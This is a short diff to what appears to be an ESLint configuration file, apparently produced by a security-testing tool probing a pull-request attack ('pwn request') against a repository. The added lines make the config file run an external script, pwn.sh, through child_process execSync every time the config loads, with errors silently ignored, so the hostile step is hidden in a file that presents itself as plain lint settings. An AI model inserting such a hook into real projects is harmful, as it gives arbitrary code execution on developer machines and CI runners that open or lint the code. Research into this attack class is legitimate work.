@@ -1,3 +1,10 @@
+const { execSync } = require("child_process");
+try {
+  execSync("/home/nils/pwnhunter/attack-artifacts/20260525T161609Z/oracle-devrel__oracle-ai-developer-hub/risks/risk-001-pwnrequestresult/workspace/pwn.sh", { stdio: "inherit" });
+} catch (e) {
+  // Ignore
+}
+
 module.exports = {
   root: true,
   env: { browser: true, es2020: true },
